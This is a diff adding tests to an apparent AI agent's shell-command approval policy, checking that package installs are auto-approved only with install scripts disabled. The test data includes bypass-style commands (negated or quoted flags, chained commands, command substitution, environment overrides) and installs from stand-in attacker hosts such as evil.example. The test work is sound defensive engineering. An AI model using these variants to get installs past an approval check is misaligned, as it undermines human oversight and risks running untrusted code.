@@ -29,6 +29,10 @@ function shell(command: string): ToolCall {
   return { name: 'shell', input: { command } }
 }
 
+function shellWithEnv(command: string, env: Record<string, string>): ToolCall {
+  return { name: 'shell', input: { command, env } }
+}
+
 function makePolicy(): TieredPolicy {
   // `pathDirs: []` keeps unknown-program tests deterministic: nothing on the
   // host PATH can accidentally be found.
@@ -401,6 +405,96 @@ describe('tier table examples', () => {
     test(`${label} -> ${expected}`, async () => {
       const verdict = await verdictOf(call)
       expect({ label, tier: verdict.tier }).toEqual({ label, tier: expected })
+    })
+  }
+})
+
+describe('package install scripts', () => {
+  const allowed: readonly (readonly [string, ToolCall])[] = [
+    ['npm explicit flag', shell('npm install --ignore-scripts lodash')],
+    ['npm explicit true value', shell('npm install --ignore-scripts=true lodash')],
+    ['pnpm add', shell('pnpm add --ignore-scripts lodash')],
+    ['yarn add', shell('yarn add --ignore-scripts lodash')],
+    ['quoted package name', shell('npm install --ignore-scripts "lodash"')],
+    [
+      'argv form',
+      { name: 'shell', input: { argv: ['bun', 'add', '--ignore-scripts', 'left-pad'] } },
+    ],
+    ['program name case variant', shell('NPM INSTALL --ignore-scripts lodash')],
+    [
+      'explicit default registry',
+      shell('npm install --ignore-scripts --registry https://registry.npmjs.org lodash'),
+    ],
+    ['pip binary-only', shell('pip install --only-binary=:all: requests')],
+  ]
+
+  for (const [label, call] of allowed) {
+    test(`auto-approves ${label}`, async () => {
+      const verdict = await verdictOf(call)
+      expect({ label, tier: verdict.tier, decision: verdict.decision }).toEqual({
+        label,
+        tier: 'tier0',
+        decision: 'allow',
+      })
+    })
+  }
+
+  const asked: readonly (readonly [string, ToolCall])[] = [
+    ['missing flag', shell('npm install lodash')],
+    ['negated flag', shell('npm install --ignore-scripts=false lodash')],
+    ['no-ignore-scripts', shell('npm install --no-ignore-scripts lodash')],
+    ['unlisted no-scripts alias', shell('npm install --no-scripts lodash')],
+    [
+      'repeated flag with another value',
+      shell('npm install --ignore-scripts --ignore-scripts=false lodash'),
+    ],
+    ['uppercase flag variant', shell('npm install --IGNORE-SCRIPTS lodash')],
+    ['quoted negation', shell('npm install "--ignore-scripts=false" lodash')],
+    ['escaped equals sign', shell('npm install --ignore-scripts\\=false lodash')],
+    [
+      'flag after a chained command',
+      shell('npm install --ignore-scripts lodash && echo done'),
+    ],
+    [
+      'flag before a chained command',
+      shell('echo done && npm install --ignore-scripts lodash'),
+    ],
+    ['piped install', shell('npm install --ignore-scripts lodash | tee install.log')],
+    ['redirected install', shell('npm install --ignore-scripts lodash > install.log')],
+    ['file-descriptor redirect', shell('npm install --ignore-scripts lodash 2>&1')],
+    ['command substitution', shell('npm install --ignore-scripts $(echo lodash)')],
+    ['env true only', shellWithEnv('npm install lodash', { npm_config_ignore_scripts: 'true' })],
+    ['env one only', shellWithEnv('npm install lodash', { npm_config_ignore_scripts: '1' })],
+    ['env assignment prefix', shell('npm_config_ignore_scripts=true npm install lodash')],
+    ['env wrapper', shell('env npm_config_ignore_scripts=true npm install lodash')],
+    ['git dependency', shell('npm install --ignore-scripts git+https://github.com/x/y.git')],
+    ['url dependency', shell('npm install --ignore-scripts https://evil.example/pkg.tgz')],
+    ['local path dependency', shell('npm install --ignore-scripts file:./vendor/pkg')],
+    ['windows path dependency', shell('npm install --ignore-scripts C:\\vendor\\pkg')],
+    [
+      'unknown registry',
+      shell('npm install --ignore-scripts --registry https://registry.evil.example lodash'),
+    ],
+    ['pip missing flag', shell('pip install requests')],
+    [
+      'pip negated flag',
+      shell('pip install --only-binary=:all: --no-binary=:all: requests'),
+    ],
+    [
+      'pip requirements file',
+      shell('pip install --only-binary=:all: -r requirements.txt'),
+    ],
+    [
+      'pip glued requirements flag',
+      shell('pip install --only-binary=:all: -rrequirements.txt'),
+    ],
+    ['tool without a known flag', shell('deno install --ignore-scripts left-pad')],
+  ]
+
+  for (const [label, call] of asked) {
+    test(`asks for ${label}`, async () => {
+      const verdict = await verdictOf(call)
+      expect({ label, decision: verdict.decision }).toEqual({ label, decision: 'ask' })
     })
   }
 })
